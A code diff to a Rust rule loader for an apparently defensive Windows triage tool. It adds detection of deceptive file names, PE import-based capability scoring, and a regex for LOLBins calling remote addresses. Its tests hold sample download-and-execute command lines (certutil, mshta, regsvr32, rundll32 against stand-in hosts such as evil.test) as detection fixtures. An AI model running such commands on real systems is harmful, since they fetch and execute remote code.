@@ -62,6 +62,72 @@ struct RawRules {
     /// Нет в своём `rules.toml` — берём из встроенных правил.
     #[serde(default)]
     fim: Option<FimRules>,
+    /// Нет в своём `rules.toml` — берём из встроенных правил.
+    #[serde(default)]
+    files: Option<FileNameRules>,
+    /// Нет в своём `rules.toml` — берём из встроенных правил.
+    #[serde(default)]
+    pe: Option<RawPe>,
+}
+
+/// Обманчивые имена файлов: двойное расширение и RLO.
+#[derive(Debug, Clone, Default, Deserialize)]
+pub struct FileNameRules {
+    /// Расширения «приманки» (документы, картинки), без точки.
+    #[serde(default)]
+    pub decoy_extensions: Vec<String>,
+    /// Исполняемые расширения, без точки.
+    #[serde(default)]
+    pub executable_extensions: Vec<String>,
+}
+
+#[derive(Debug, Clone, Deserialize)]
+struct RawPe {
+    report_score: u32,
+    max_score: u32,
+    #[serde(default)]
+    packer_sections: Vec<(String, String)>,
+    #[serde(default)]
+    capabilities: Vec<PeCapability>,
+}
+
+/// Возможность программы по таблице импорта (инъекция, кейлоггер…).
+#[derive(Debug, Clone, Deserialize)]
+pub struct PeCapability {
+    pub id: String,
+    pub name: String,
+    pub mitre: String,
+    pub score: u32,
+    /// Сколько групп должно совпасть; по умолчанию — все.
+    #[serde(default)]
+    pub min_groups: Option<usize>,
+    /// Группы функций: в группе достаточно одной.
+    pub groups: Vec<Vec<String>>,
+}
+
+impl PeCapability {
+    /// Совпала ли возможность для набора импортов (имена в нижнем регистре).
+    pub fn matches(&self, imports: &HashSet<String>) -> bool {
+        let hit = self
+            .groups
+            .iter()
+            .filter(|g| g.iter().any(|f| imports.contains(&f.to_lowercase())))
+            .count();
+        let need = self.min_groups.unwrap_or(self.groups.len()).max(1);
+        hit >= need
+    }
+}
+
+/// Правила статического анализа PE.
+#[derive(Debug, Clone, Default)]
+pub struct PeRules {
+    /// Порог оценки, с которого эвристика становится находкой.
+    pub report_score: u32,
+    /// Потолок оценки эвристики (ниже порога ALERT).
+    pub max_score: u32,
+    /// Имя секции в нижнем регистре → упаковщик.
+    pub packer_sections: Vec<(String, String)>,
+    pub capabilities: Vec<PeCapability>,
 }
 
 /// Контроль целостности файлов: какие файлы хэшировать при каждом триаже.
@@ -115,6 +181,9 @@ struct RawPatterns {
     proxy_exec_target: String,
     powershell_suspicious: String,
     strong_cmdline: String,
+    /// Нет в своём `rules.toml` — берём из встроенных правил.
+    #[serde(default)]
+    lolbin_remote: Option<String>,
 }
 
 #[derive(Debug, Deserialize)]
@@ -192,6 +261,8 @@ pub struct Patterns {
     pub proxy_exec_target: Regex,
     pub powershell_suspicious: Regex,
     pub strong_cmdline: Regex,
+    /// LOLBin с адресом в интернете или сетевой шарой — сильный индикатор.
+    pub lolbin_remote: Regex,
 }
 
 #[derive(Debug, Clone)]
@@ -227,6 +298,8 @@ pub struct Rules {
     pub critical_event_ids: Vec<u32>,
     pub mitre: Vec<MitreRule>,
     pub fim: FimRules,
+    pub files: FileNameRules,
+    pub pe: PeRules,
 }
 
 fn re(pattern: &str) -> Result<Regex, RulesError> {
@@ -311,6 +384,12 @@ impl Rules {
             proxy_exec_target: re(&pt.proxy_exec_target)?,
             powershell_suspicious: re(&pt.powershell_suspicious)?,
             strong_cmdline: re(&pt.strong_cmdline)?,
+            lolbin_remote: re(&match pt.lolbin_remote {
+                Some(p) => p,
+                None => builtin_part::<OnlyPatterns>()
+                    .map(|o| o.patterns.lolbin_remote)
+                    .unwrap_or_else(|| "$^".into()),
+            })?,
         };
 
         let n = raw.network;
@@ -354,12 +433,69 @@ impl Rules {
                 Some(f) => f,
                 None => builtin_fim(),
             },
+            files: normalize_files(match raw.files {
+                Some(f) => f,
+                None => builtin_part::<OnlyFiles>()
+                    .map(|o| o.files)
+                    .unwrap_or_default(),
+            }),
+            pe: match raw.pe.or_else(|| builtin_part::<OnlyPe>().map(|o| o.pe)) {
+                Some(p) => PeRules {
+                    report_score: p.report_score,
+                    // Эвристика не должна доходить до ALERT (карантин)
+                    max_score: p.max_score.min(79),
+                    packer_sections: p
+                        .packer_sections
+                        .into_iter()
+                        .map(|(s, n)| (s.to_lowercase(), n))
+                        .collect(),
+                    capabilities: p.capabilities,
+                },
+                None => PeRules::default(),
+            },
         })
     }
 
     /// Адрес не из частных сетей (внешнее соединение).
     pub fn is_external_ip(&self, addr: &str) -> bool {
         !self.network.private_ip.is_match(addr)
+    }
+}
+
+#[derive(Deserialize)]
+struct OnlyFiles {
+    files: FileNameRules,
+}
+
+#[derive(Deserialize)]
+struct OnlyPe {
+    pe: RawPe,
+}
+
+#[derive(Deserialize)]
+struct OnlyPatterns {
+    patterns: OnlyLolbinRemote,
+}
+
+#[derive(Deserialize)]
+struct OnlyLolbinRemote {
+    lolbin_remote: String,
+}
+
+/// Раздел встроенных правил (для своего `rules.toml` без этого раздела).
+fn builtin_part<T: serde::de::DeserializeOwned>() -> Option<T> {
+    toml::from_str::<T>(DEFAULT_RULES).ok()
+}
+
+fn normalize_files(f: FileNameRules) -> FileNameRules {
+    let clean = |v: Vec<String>| {
+        v.into_iter()
+            .map(|e| e.trim_start_matches('.').to_lowercase())
+            .collect()
+    };
+    FileNameRules {
+        decoy_extensions: clean(f.decoy_extensions),
+        executable_extensions: clean(f.executable_extensions),
     }
 }
 
@@ -387,6 +523,78 @@ mod tests {
         assert_eq!(r.persistence.run_keys.len(), 5);
         assert!(r.fim.files.iter().any(|f| f.ends_with(r"\hosts")));
         assert!(r.fim.accessibility.contains(&"sethc.exe".to_string()));
+        assert!(r.files.executable_extensions.contains(&"exe".to_string()));
+        assert!(r.pe.packer_sections.iter().any(|(s, _)| s == "upx0"));
+        assert!(r
+            .pe
+            .capabilities
+            .iter()
+            .any(|c| c.id == "process_injection"));
+        assert!(r.pe.max_score < 80);
+    }
+
+    #[test]
+    fn lolbin_remote_pattern() {
+        let r = Rules::builtin();
+        let p = &r.patterns.lolbin_remote;
+        assert!(p.is_match(r"certutil.exe -urlcache -f http://x.test/a.exe a.exe"));
+        assert!(p.is_match(r"C:\Windows\System32\mshta.exe https://x.test/a.hta"));
+        assert!(p.is_match(
+            r#""C:\Windows\System32\regsvr32.exe" /s /n /u /i:http://x.test/a.sct scrobj.dll"#
+        ));
+        assert!(p.is_match(r"rundll32.exe \\evil.test\share\x.dll,Entry"));
+        assert!(!p.is_match(r"rundll32.exe C:\Windows\System32\shell32.dll,Control_RunDLL"));
+        assert!(!p.is_match(r"C:\Program Files\App\app.exe --url https://example.com"));
+    }
+
+    #[test]
+    fn capability_groups() {
+        let r = Rules::builtin();
+        let inj =
+            r.pe.capabilities
+                .iter()
+                .find(|c| c.id == "process_injection")
+                .unwrap();
+        let set = |v: &[&str]| v.iter().map(|s| s.to_lowercase()).collect::<HashSet<_>>();
+        assert!(inj.matches(&set(&[
+            "VirtualAllocEx",
+            "WriteProcessMemory",
+            "CreateRemoteThread"
+        ])));
+        assert!(!inj.matches(&set(&["VirtualAllocEx", "WriteProcessMemory"])));
+        let ad =
+            r.pe.capabilities
+                .iter()
+                .find(|c| c.id == "anti_debug")
+                .unwrap();
+        assert!(!ad.matches(&set(&["IsDebuggerPresent", "OutputDebugStringW"])));
+        assert!(ad.matches(&set(&[
+            "IsDebuggerPresent",
+            "OutputDebugStringW",
+            "CheckRemoteDebuggerPresent"
+        ])));
+    }
+
+    #[test]
+    fn custom_rules_without_new_sections_use_builtin() {
+        let cut = |text: &str, header: &str| {
+            let start = text.find(header).unwrap();
+            let end = text[start + 1..]
+                .find("\n[fim]")
+                .map_or(text.len(), |e| start + 1 + e + 1);
+            format!("{}{}", &text[..start], &text[end..])
+        };
+        let custom = cut(DEFAULT_RULES, "[files]");
+        assert!(!custom.contains("[pe]"));
+        let custom = custom
+            .lines()
+            .filter(|l| !l.starts_with("lolbin_remote"))
+            .collect::<Vec<_>>()
+            .join("\n");
+        let r = Rules::parse(&custom).unwrap();
+        assert!(!r.files.decoy_extensions.is_empty());
+        assert!(!r.pe.capabilities.is_empty());
+        assert!(r.patterns.lolbin_remote.is_match("mshta http://x.test/a"));
     }
 
     #[test]
